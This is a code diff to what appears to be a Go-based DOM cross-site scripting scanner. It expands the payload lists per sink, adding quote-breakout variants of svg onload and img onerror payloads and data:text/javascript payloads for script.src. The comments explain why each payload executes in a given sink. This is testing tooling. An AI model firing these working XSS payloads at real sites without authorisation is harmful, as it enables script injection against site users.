@@ -23,15 +23,33 @@ const maxDOMParamsPerPage = 12
 // eval takes JS code, location takes a URL. Firing one and the same payload at every sink
 // only misses everywhere.
 func sinkPayloads(sink, token string) []string {
-	switch sink {
-	case "innerHTML", "outerHTML", "insertAdjacentHTML", "document.write", "document.writeln":
+	// Every sink that parses its input as HTML wants the same shapes, so drive them all off
+	// htmlSinks (anglegate.go), which is the canonical list. Naming only a few of them here left
+	// jQuery.html, shadowRoot.innerHTML, iframe.srcdoc, DOMParser.parseFromString and the rest
+	// falling through to the generic tail below, which carries no quote breakout at all -- a sink
+	// gated as HTML up there has to be paid out as HTML down here.
+	if htmlSinks[sink] {
 		// innerHTML does not execute a script tag, a tag with an event handler is required.
-		// The form with a closing tag at the end is more reliable with jQuery's .html().
+		//
+		// Both tag shapes are kept, because which of them fires depends on the sink: measured
+		// against jQuery's .html(), <svg onload> did NOT run while <img src=x onerror> did, so
+		// neither one on its own covers the ground.
+		//
+		// The data is often concatenated into an attribute of a tag the page is building, so the
+		// quote has to be closed before the tag can be: both quote styles are tried. Without the
+		// single-quoted form a sink like
+		//     html += "<img src='/img/" + tainted + ".jpg'>"
+		// is reported as a clean data flow and never exploited.
 		return []string{
 			"<svg onload=alert(" + token + ")></svg>",
 			"<img src=x onerror=alert(" + token + ")>",
 			"\"><svg onload=alert(" + token + ")></svg>",
+			"\"><img src=x onerror=alert(" + token + ")>",
+			"'><svg onload=alert(" + token + ")></svg>",
+			"'><img src=x onerror=alert(" + token + ")>",
 		}
+	}
+	switch sink {
 	case "eval", "setTimeout", "setInterval", "Function",
 		"jQuery.globalEval", "setAttribute:onerror":
 		// These few take JS code. The data is often concatenated into a string literal,
@@ -42,8 +60,17 @@ func sinkPayloads(sink, token string) []string {
 			"\x22;alert(" + token + ");//",
 			"\x27;alert(" + token + ");//",
 		}
+	case "script.src":
+		// A <script> element runs what it fetches as code, so neither of the two URL payloads below
+		// does anything here: javascript: is not fetched at all, and a data: URL typed text/html is
+		// fetched and then dropped, because a script element will not execute an HTML media type.
+		// It has to be a JavaScript media type.
+		return []string{
+			"data:text/javascript,alert(" + token + ")",
+			"data:application/javascript,alert(" + token + ")",
+		}
 	case "location.assign", "location.replace", "location.href",
-		"window.open", "a.href", "script.src", "iframe.src",
+		"window.open", "a.href", "iframe.src",
 		"form.action", "object.data", "setAttribute:href", "setAttribute:src",
 		"setAttribute:action", "setAttribute:formaction":
 		// These few take a URL. A pseudo-protocol is the only way out, an ordinary HTML fragment means nothing here.
